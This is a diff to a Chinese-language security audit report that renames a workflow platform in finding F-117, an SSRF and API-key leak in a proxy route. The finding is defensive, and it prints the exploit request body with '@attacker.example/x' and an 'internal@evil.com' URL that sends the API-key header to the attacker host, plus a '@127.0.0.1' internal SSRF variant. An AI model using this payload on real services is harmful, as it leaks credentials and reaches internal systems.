@@ -1639,17 +1639,17 @@
 
 ### 第五轮 D：jobs 与上游代理面
 
-### F-117 `/n8n/workflow/run` 用户可控 `webhookPath` 拼接基址 → N8N_API_KEY 外泄 + SSRF
+### F-117 `/旧工作流平台/workflow/run` 用户可控 `webhookPath` 拼接基址 → 旧工作流平台_API_KEY 外泄 + SSRF
 
 - **严重度**：P1
 - **文件与行号**：`apps/api/src/routes/ai-vendors/proxy-tools.ts:844-846`、`:852`、`:121-125`；`apps/api/src/routes/ai-vendors/_shared.ts:424-429`、`:1066`
-- **触发路径**：已登录用户 `POST /api/ai/n8n/workflow/run`，body `{"webhookPath":"@attacker.example/x","inputData":{}}`（不带 `workflowId`）。
-- **根因**：`webhookPath` 仅 `z.string().optional()`，无相对路径校验；直接 `\`${base.origin}${body.webhookPath}\`` 拼接。`https://n8n.internal@evil.com/x` 被 URL 解析为 host=evil.com，`fetch` 把 `X-N8N-API-KEY` 发往攻击者；`boundedEgressFetch` 无主机白名单。
+- **触发路径**：已登录用户 `POST /api/ai/旧工作流平台/workflow/run`，body `{"webhookPath":"@attacker.example/x","inputData":{}}`（不带 `workflowId`）。
+- **根因**：`webhookPath` 仅 `z.string().optional()`，无相对路径校验；直接 `\`${base.origin}${body.webhookPath}\`` 拼接。`https://旧工作流平台.internal@evil.com/x` 被 URL 解析为 host=evil.com，`fetch` 把 `X-旧工作流平台-API-KEY` 发往攻击者；`boundedEgressFetch` 无主机白名单。
 - **证据**：
   - `proxy-tools.ts:844-846`：`const url = body.workflowId ? ... : \`${base.origin}${body.webhookPath ?? '/webhook'}\``
-  - `:852`：`headers: { 'Content-Type': 'application/json', 'X-N8N-API-KEY': key }`
-  - `_shared.ts:1066`：`n8n: { keyEnv: 'N8N_API_KEY', authHeader: (key) => ({ 'X-N8N-API-KEY': key }) }`
-- **影响面**：任意登录用户可把平台 n8n Key 送到任意外部/内网端点（`@127.0.0.1:9200/x` 即内网 SSRF 且带密钥头）。
+  - `:852`：`headers: { 'Content-Type': 'application/json', 'X-旧工作流平台-API-KEY': key }`
+  - `_shared.ts:1066`：`旧工作流平台: { keyEnv: '旧工作流平台_API_KEY', authHeader: (key) => ({ 'X-旧工作流平台-API-KEY': key }) }`
+- **影响面**：任意登录用户可把平台 旧工作流平台 Key 送到任意外部/内网端点（`@127.0.0.1:9200/x` 即内网 SSRF 且带密钥头）。
 - **建议修法**：用 `new URL(webhookPath ?? '/webhook', base.origin)` 并断言 `u.origin === base.origin && !u.username && !u.password`；schema 拒绝 `@`/`\`/`//`。
 - **是否当场可修**：是。
 
@@ -8419,7 +8419,7 @@
 ### 第四轮覆盖（五路并行）
 - 鉴权授权：`auth.ts`、`auth-extended.ts`、`auth-identity.ts`、`auth-carrier.ts`、`auth-codes.ts`、`auth-passkey.ts`、`auth-sso.ts`、`mfa.ts`、`security.ts`、`user-security-routes.ts`、`user/ip-whitelist-guard.ts`、`rbac.ts`、`oauth-authorization-server.ts`、`oauth-keys.ts`、`oauth-register.ts`、`oauth-tokens.ts`、`member.ts`、`teams.ts`、`organization.ts`、`tenant.ts`、`workspace-permissions.ts`、`user/member-routes.ts`；`plugins/auth.ts`、`internal-secret-auth.ts`、`internal-service-ticket.ts`、`mtls.ts`、`network-segment.ts`、`lazy-admin-guard.ts`、`tenant-db-isolation.ts`、`csrf.ts`。
 - 资金积分：`wallet.ts`、`finance.ts`、`user/fund-routes.ts`、`earnings-routes.ts`、`user/withdrawal-routes.ts`、`order.ts`、`points-mall-user.ts`、`gamification.ts`、`live-gifts.ts`、`rewarded-video-ad.ts`、`tbox-points.ts`、`user/payment-routes.ts`、`distribution.ts`、`refund-audit.ts`、`billing.ts`、`credits-usage.ts`、`tbox.ts`；`db/fund-queries.ts`、`order-queries.ts`、`commission-queries.ts`、`gamification-queries.ts`、`billing-queries.ts`。
-- 输入面：`share-content.ts`、`url-preview.ts`、`embed-proxy.ts`、`n8n-proxy.ts`、`checkin-proxy.ts`、`ai-skills-proxy.ts`、`ai-marking-proxy.ts`、`oss.ts`、`downloads.ts`、`resource.ts`、`legacy-oss.ts`、`other/oss-resource-routes.ts`、`file-version.ts`、`github-webhook.ts`、`webhooks.ts`、`webhooks-trigger.ts`、`sms-callback.ts`、`callback-log.ts`、`developer/webhooks.ts`、`cli-import.ts`、`gen-table.ts`、`other/pdf-routes.ts`、`other/image-gen-routes.ts`；`plugins/upload-scanner.ts`、`sqli-guard.ts`、`xss-protection.ts`、`prompt-injection-guard.ts`、`http-conn-guard.ts`。
+- 输入面：`share-content.ts`、`url-preview.ts`、`embed-proxy.ts`、`旧工作流平台-proxy.ts`、`checkin-proxy.ts`、`ai-skills-proxy.ts`、`ai-marking-proxy.ts`、`oss.ts`、`downloads.ts`、`resource.ts`、`legacy-oss.ts`、`other/oss-resource-routes.ts`、`file-version.ts`、`github-webhook.ts`、`webhooks.ts`、`webhooks-trigger.ts`、`sms-callback.ts`、`callback-log.ts`、`developer/webhooks.ts`、`cli-import.ts`、`gen-table.ts`、`other/pdf-routes.ts`、`other/image-gen-routes.ts`；`plugins/upload-scanner.ts`、`sqli-guard.ts`、`xss-protection.ts`、`prompt-injection-guard.ts`、`http-conn-guard.ts`。
 - DB 查询层：`order-queries`、`fund-queries`、`commission-queries`、`gamification-queries`、`billing-queries`、`knowledge-queries`、`live-queries`、`member-queries`、`member-extended-queries`、`rbac-queries`、`agent-queries`、`agents-queries`、`agent-chat-queries`、`agent-team-queries`、`resource-queries`、`workflow-queries`、`workspace-queries`、`workspace-permission-queries`、`certificate-queries`、`sms-receive-queries`、`oauth-token-queries`、`security-logs-queries`、`statistics-queries`、`sql-event-bus`。
 - v1/worker：`v1-responses`、`v1-messages`、`v1-gemini`、`v1-realtime`、`v1-batches`、`v1-midjourney`、`v1-rerank-moderations`、`v1-codebase-search`、`v1-apply-diff`、`v1-protocol-*`、`v1-shared`、`v1-public`、`v1-ai-core`、`v1-knowledge-tools`；`ai-vendors/proxy-openai-compat`、`proxy-media`、`proxy-tools`、`luyala`、`_shared`；`workers/batch-worker`、`ai-callback-worker`、`notification-dispatch-worker`、`notification-worker`、`registry-sync-worker`、`relay-health-check-worker`、`usdt-payment-worker`；`queue/batch-queue`、`plugins/queue`。
 
